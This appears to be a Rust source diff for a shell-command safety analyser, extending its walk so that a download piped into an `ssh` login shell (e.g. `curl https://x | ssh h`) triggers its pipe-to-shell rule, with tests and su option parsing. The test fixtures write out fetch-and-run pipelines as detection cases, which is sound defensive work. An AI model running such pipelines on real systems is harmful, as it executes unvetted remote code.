@@ -489,7 +489,7 @@ pub struct Invocation {
     /// The previous pipeline stage's command name, if this command runs in a
     /// later stage: as that stage itself, or inside a compound stage or a
     /// function called as one, or in the remote program of an `ssh` command
-    /// that is one.
+    /// that is one, or as the login shell of one with no remote command.
     pub piped_from: Option<String>,
     /// Text `xargs` reads its arguments from, when known.
     pub xargs_input: Option<String>,
@@ -2526,7 +2526,9 @@ impl Walker<'_> {
     /// side, unless `-n`, or `-f` which implies it, reads `/dev/null`. The
     /// remote command reads what this one does, so it is piped from the
     /// stage `stdin_from` names, and a shell in it carries that producer as
-    /// one in a compound pipeline stage does.
+    /// one in a compound pipeline stage does. With no remote command, the
+    /// login shell ssh starts reads that input as its program, as a `bash`
+    /// on the pipe does (loom-guard#171).
     fn ssh(&mut self, inv: &Invocation, _sc: &mut Scope, stdin_from: Option<&str>) {
         let mut rest = inv.args();
         let mut saw_host = false;
@@ -2608,8 +2610,16 @@ impl Walker<'_> {
             ..Scope::default()
         };
         if rest.is_empty() {
-            // `ssh h <<EOF`: a login shell reading its program from stdin.
+            // `ssh h <<EOF`, `curl … | ssh h`: a login shell reading its
+            // program from stdin. Which shell the host runs is unknown, so
+            // the walk records it as the generic one, on the input ssh
+            // forwards and piped from the stage ssh reads, ahead of the
+            // program it reads.
             if forwards {
+                let mut login = Invocation::new(vec![Arg::lit("sh")], None);
+                login.stdin = inv.stdin.clone();
+                login.piped_from = stdin_from.map(str::to_owned);
+                self.out.invocations.push(login);
                 self.stdin_payload(inv, &mut remote);
             }
             return;
@@ -2639,7 +2649,8 @@ impl Walker<'_> {
     /// program. Without `-c` the shell is a command of its own, as the root
     /// shell of `sudo -s` is: named by `-s`, or by `$SHELL` where the
     /// environment is kept; else the user's shell is not known and stands
-    /// as `sh`. The words after the user are the shell's own arguments.
+    /// as `sh`, on purpose also where the walk cannot read what `-s` names.
+    /// The words after the user are the shell's own arguments.
     fn su(&mut self, inv: &Invocation, sc: &mut Scope, stdin_from: Option<&str>) {
         let Some(run) = su_run(inv.args()) else {
             return;
@@ -3270,7 +3281,9 @@ struct Su {
 
 /// What `su` runs. Options go anywhere before `--`, past the user too.
 /// `None`: su exits before running anything (`--help`, `--version`, `-u`,
-/// which only runuser takes, or an option left without its operand).
+/// which only runuser takes, or an option left without its operand). Any
+/// other option su would reject is ignored, so what follows it is still
+/// judged.
 fn su_run(args: &[Arg]) -> Option<Su> {
     let mut su = Su {
         command: None,
@@ -3305,6 +3318,9 @@ fn su_run(args: &[Arg]) -> Option<Su> {
                 "preserve-environment" => su.preserved = true,
                 "login" => login = true,
                 "fast" | "pty" => {}
+                "group" | "supp-group" | "whitelist-environment" => {
+                    operand(&mut i)?;
+                }
                 "help" | "version" | "user" => return None,
                 _ => {}
             }
@@ -5114,19 +5130,29 @@ mod tests {
 
     /// loom-guard#85: with no remote command, `ssh h <<'EOF'` is a login
     /// shell reading its program from stdin, whose commands read nothing;
-    /// with `-n` it reads nothing either.
+    /// with `-n` it reads nothing either. The login shell is an invocation
+    /// too (loom-guard#171).
     #[test]
     fn an_ssh_login_shell_reads_its_program_from_stdin() {
-        for (src, before) in [
-            ("ssh h <<'EOF'\ntouch a\nEOF\n", 0),
-            ("ssh h <<< 'touch a'", 0),
-            ("echo 'touch a' | ssh h", 1),
+        // The login shell is recorded on what the ssh command reads, from
+        // the stage before it when a pipe, and its commands read nothing.
+        for (src, before, program, producer) in [
+            ("ssh h <<'EOF'\ntouch a\nEOF\n", None, "touch a\n", None),
+            ("ssh h <<< 'touch a'", None, "touch a", None),
+            ("echo 'touch a' | ssh h", Some("echo touch a"), "touch a\n", Some("echo")),
         ] {
             let w = run(src, "/s");
-            let n = names(&w);
-            assert!(n.contains(&"touch a".to_owned()), "{src:?}: {n:?}");
-            assert!(n.contains(&"ssh h".to_owned()), "{src:?}: {n:?}");
-            assert_eq!(n.len(), before + 2, "{src:?}: {n:?}");
+            let mut expected = before.into_iter().collect::<Vec<_>>();
+            expected.extend(["sh", "touch a", "ssh h"]);
+            assert_eq!(names(&w), expected, "{src:?}");
+            let login = w
+                .invocations
+                .iter()
+                .find(|i| i.name() == Some("sh"))
+                .unwrap();
+            assert_eq!(login.cwd, None, "{src:?}");
+            assert_eq!(login.stdin, Some(Stdin::Text(program.to_owned())), "{src:?}");
+            assert_eq!(login.piped_from.as_deref(), producer, "{src:?}");
             let touch = w
                 .invocations
                 .iter()
@@ -5134,6 +5160,7 @@ mod tests {
                 .unwrap();
             assert_eq!(touch.cwd, None, "{src:?}");
             assert!(touch.stdin.is_none(), "{src:?}");
+            assert!(touch.piped_from.is_none(), "{src:?}");
             assert!(w.unresolved.is_empty(), "{src:?}: {:?}", w.unresolved);
         }
         for src in [
@@ -5143,6 +5170,7 @@ mod tests {
         ] {
             let w = run(src, "/s");
             assert!(!names(&w).iter().any(|n| n.starts_with("touch")), "{src:?}: {:?}", names(&w));
+            assert!(!names(&w).contains(&"sh".to_owned()), "{src:?}: {:?}", names(&w));
             assert!(w.unresolved.is_empty(), "{src:?}: {:?}", w.unresolved);
         }
     }
@@ -5723,6 +5751,8 @@ mod tests {
             "su -P",
             "su -g root",
             "su -w HOME,LANG",
+            "su --whitelist-environment HOME,LANG",
+            "su --group root --supp-group wheel",
             "sudo su",
             "sudo su -",
             "timeout 5 su",
@@ -5744,6 +5774,14 @@ mod tests {
         assert_eq!(argv("SHELL=/bin/zsh su"), ["sh"]);
         assert_eq!(argv("SHELL=/bin/zsh su -lp"), ["sh"]);
         assert_eq!(argv("su"), ["sh"]);
+        // A long option's operand is not the user.
+        for options in [
+            "--group root",
+            "--supp-group wheel",
+            "--whitelist-environment HOME,LANG",
+        ] {
+            assert_eq!(argv(&format!("su {options} root a.sh")), ["sh a.sh"], "{options}");
+        }
         // What `-s` names is recorded as it is, walked as a shell only if it is one.
         let w = run(&curl("su -s /bin/cat"), "/s");
         assert_eq!(names(&w), ["curl https://x", "/bin/cat", "su -s /bin/cat"]);
@@ -5781,5 +5819,103 @@ mod tests {
         for stage in ["su --help", "su -V", "su -h", "su -u root"] {
             assert_eq!(piped(&curl(stage)), [], "{stage}");
         }
+    }
+
+    /// loom-guard#171: with no remote command, `curl … | ssh h` feeds the
+    /// download to the login shell ssh starts. The walk read the forwarded
+    /// input as that shell's program but recorded no shell for it, so the
+    /// pipe-to-shell rule, which takes a shell piped from a download, did not
+    /// fire where it does for `curl … | bash` and `curl … | ssh h 'bash'`.
+    #[test]
+    fn an_ssh_login_shell_is_piped_from_the_stage_before_the_ssh_command() {
+        let login = |src: &str| {
+            run(src, "/s")
+                .invocations
+                .into_iter()
+                .find(|i| i.name() == Some("sh"))
+        };
+        let curl = |stage: &str| ["cur", "l https://x | ", stage].concat();
+        let reader = login(&curl("ssh h")).unwrap();
+        assert_eq!(reader.piped_from.as_deref(), Some("curl"));
+        assert_eq!(reader.stdin, Some(Stdin::Unknown));
+        assert_eq!(reader.cwd, None);
+        assert!(reader.args().is_empty());
+        // Past options and a launcher, inside a compound stage, through a
+        // function called as the stage, through a second hop, and with the
+        // option letters of an identity filename as data.
+        for stage in [
+            "ssh -p 2222 h",
+            "ssh -i key user@h",
+            "sudo ssh h",
+            "timeout 5 ssh h",
+            "{ ssh h; }",
+            "( ssh h )",
+            "ssh -o StdinNull=no h",
+            "ssh -qi keyGnf h",
+            "ssh -- h",
+            "ssh h --",
+            "ssh h \"ssh h2\"",
+            "ssh h 'ssh h2'",
+        ] {
+            let reader = login(&curl(stage)).unwrap_or_else(|| panic!("{stage}"));
+            assert_eq!(reader.piped_from.as_deref(), Some("curl"), "{stage}");
+        }
+        let producer = |src: &str| login(src).map(|i| i.piped_from);
+        // The ssh command inside a function called as the stage.
+        assert_eq!(
+            producer(&["f() { ssh h; }; ", &curl("f")].concat())
+                .flatten()
+                .as_deref(),
+            Some("curl")
+        );
+        // The stage before it, whatever its name.
+        assert_eq!(
+            producer(&["wg", "et https://x | ssh h"].concat())
+                .flatten()
+                .as_deref(),
+            Some("wget")
+        );
+        // `-n`, and `-f` which implies it: ssh reads /dev/null and starts no
+        // shell on the pipe. Nor with a sessionless or inspection-only run.
+        for stage in [
+            "ssh -n h",
+            "ssh -f h",
+            "ssh -nf h",
+            "ssh -fnq h",
+            "ssh -qn h",
+            "ssh -o StdinNull=yes h",
+            "ssh -o ForkAfterAuthentication=yes h",
+            "ssh -N h",
+            "ssh -o SessionType=none h",
+            "ssh -G h",
+            "ssh h -G",
+        ] {
+            assert!(login(&curl(stage)).is_none(), "{stage}");
+        }
+        // A dup of stdin onto itself leaves the pipe there.
+        for redirs in ["<&0", "0<&0"] {
+            let reader = login(&curl(&format!("ssh h {redirs}"))).unwrap();
+            assert_eq!(reader.piped_from.as_deref(), Some("curl"), "{redirs}");
+        }
+        // What the ssh command reads itself is what the login shell reads: a
+        // redirect on it replaces the pipe.
+        for redirs in ["</dev/null", "<<< 'echo safe'", "<&3", "<&-"] {
+            let src = ["exec 3<<<'echo safe'; ", &curl(&format!("ssh h {redirs}"))].concat();
+            let reader = login(&src).unwrap_or_else(|| panic!("{redirs}"));
+            assert_eq!(reader.piped_from, None, "{redirs}");
+        }
+        for src in [
+            curl("{ ssh h; } </dev/null"),
+            ["f() { ssh h; }; ", &curl("f </dev/null")].concat(),
+        ] {
+            let reader = login(&src).unwrap_or_else(|| panic!("{src}"));
+            assert_eq!(reader.piped_from, None, "{src}");
+        }
+        // Not the download's output: another producer, or not a pipeline stage.
+        assert_eq!(producer("echo hello | ssh h").flatten().as_deref(), Some("echo"));
+        assert_eq!(producer("ssh h").flatten().as_deref(), None);
+        assert_eq!(producer(&curl("true && ssh h")).flatten().as_deref(), None);
+        assert!(login("ssh h").is_some());
+        assert!(login(&curl("true && ssh h")).is_some());
     }
 }
